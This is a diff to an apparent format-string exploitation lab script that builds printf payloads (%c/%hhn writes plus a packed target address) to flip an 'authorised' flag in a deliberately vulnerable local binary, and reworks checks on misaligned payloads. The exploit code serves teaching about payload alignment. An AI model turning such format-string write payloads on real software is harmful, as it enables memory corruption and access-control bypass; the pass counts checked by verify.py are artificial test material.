@@ -7,7 +7,7 @@ Needs gcc and nothing else. No debugger, no pwntools. The target contains one
 bug: it hands your input straight to printf as a format string. Everything
 below is what that one line allows.
 
-The last line is the one verify.py checks: "7 passed, 0 failed".
+The last line is the one verify.py checks: "8 passed, 0 failed".
 """
 
 import os
@@ -129,15 +129,44 @@ def main():
     print("  flag printed: %s, exit %d" % (FLAG_TEXT in out, rc))
     check("wrote 1 into authorised and the flag came out", FLAG_TEXT in out)
 
-    # --- the habit: a payload that is one slot out of place ---
-    off = ("%%%d$c%%%d$hhn" % (base + 1, base + 2)).encode().ljust(8, b".")
-    off = off + b"........" + struct.pack("<Q", auth) + b"\n"
-    rc, out = run(off)
-    sig = abs(rc) if rc < 0 else 0
-    print("  one slot off: killed by signal %d, flag printed: %s"
-          % (sig, FLAG_TEXT in out))
-    check("an address one slot off crashes instead of writing the right byte",
-          FLAG_TEXT not in out)
+    # --- the habit: the address one slot past the slot the write names ---
+    #
+    # Each 8-byte slot is one printf argument: the buffer starts at `base`, so
+    # slot k begins at byte 8*(k-base). The write names base+2 and the address
+    # has to sit there. Padding to 24 (not 16) moves the address one slot
+    # later, to base+3, and leaves the recipe untouched -- so %8$hhn writes
+    # into argument base+2, which is now padding, and the count lands in
+    # 0x2e2e2e2e2e2e2e2e. That is the failure this file is about.
+    #
+    # Padding to 8 is NOT that failure, and the first version of this check
+    # claimed it was. The recipe is ten bytes already, so ljust(8) changes
+    # nothing: the address starts at byte 18 and straddles two slots. Both die
+    # with signal 11, so the next check makes the difference visible instead of
+    # trusting a label. (Dylan, 2026-11-03: "the label carries the claim, the
+    # assertion doesn't.")
+    recipe = ("%%%d$c%%%d$hhn" % (base + 1, base + 2)).encode()
+    addr = struct.pack("<Q", auth)
+    off = recipe.ljust(24, b".") + addr + b"\n"
+    rc_off, out_off = run(off)
+    print("  one slot off: address at byte 24, %%%d$hhn still names slot %d, "
+          "killed by signal %d, flag printed: %s"
+          % (base + 2, base + 2,
+             abs(rc_off) if rc_off < 0 else 0, FLAG_TEXT in out_off))
+    check("an address one slot past the slot the write names dies on the write",
+          rc_off != 0 and FLAG_TEXT not in out_off)
+
+    # A different fault, the same words on screen. ljust(8) is a no-op on a
+    # ten-byte recipe, so this payload puts the address at byte 18, across two
+    # slots, and dies reading a pointer nobody chose. If both outputs match,
+    # then "it crashed" cannot tell you which mistake you made.
+    mis = recipe.ljust(8, b".") + b"........" + addr + b"\n"
+    rc_mis, out_mis = run(mis)
+    print("  misaligned: ljust(8) is a no-op on a %d-byte recipe, address at byte %d, "
+          "killed by signal %d, same output as above: %s"
+          % (len(recipe), len(recipe.ljust(8, b".")) + 8,
+             abs(rc_mis) if rc_mis < 0 else 0, out_mis == out_off))
+    check("a crash names nothing: two different payload faults read the same",
+          out_mis == out_off)
 
     passed = sum(RESULTS)
     print("%d passed, %d failed" % (passed, len(RESULTS) - passed))
